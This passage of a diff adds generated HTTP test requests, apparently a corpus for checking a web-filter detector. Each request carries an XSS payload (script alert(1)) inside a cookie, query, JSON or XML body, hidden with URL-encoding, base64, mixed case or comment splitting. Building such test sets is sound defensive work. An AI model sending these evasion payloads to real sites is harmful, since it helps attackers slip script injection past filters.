+      "Accept": "*/*",
+      "Cookie": "session=%3C%21%5BCDATA%5B%3CSCRIPT%3EALERT%281%29%3C%2FSCRIPT%3E%5D%5D%3E",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-script/cookie/cdata/case-mixed",
+    "path": "/search",
+    "surrounding": "cdata"
+  },
+  {
+    "body": "{\"q\":\"ordinary note PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg== closing note\"}",
+    "carrier": "json",
+    "encoding": "base64",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/json",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/xss/xss-script/json/between_words/base64",
+    "path": "/api/data",
+    "surrounding": "between_words"
+  },
+  {
+    "body": "",
+    "carrier": "query",
+    "encoding": "plain",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "GET",
+    "name": "generated/xss/xss-script/query/alone/plain",
+    "path": "/search?q=%3Cscript%3Ealert%281%29%3C%2Fscript%3E",
+    "surrounding": "alone"
+  },
+  {
+    "body": "<SCRIPT>ALER<!-- note -->T(1)</SCRIPT>",
+    "carrier": "xml",
+    "encoding": "case-mixed",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/xss/xss-script/xml/comment/case-mixed",
+    "path": "/api/feed",
+    "surrounding": "comment"
+  },
+  {
+    "body": "<script>aler<!-- note -->t(1)</script>",
+    "carrier": "xml",
+    "encoding": "plain",
+    "family": "xss",
+    "headers": {
+      "Accept": "*/*",
+      "Content-Type": "application/xml",
+      "User-Agent": "Aegis-generated-requests/1.0"
+    },
+    "method": "POST",
+    "name": "generated/xss/xss-script/xml/comment/plain",
+    "path": "/api/feed",
+    "surrounding": "comment"
+  }
+]
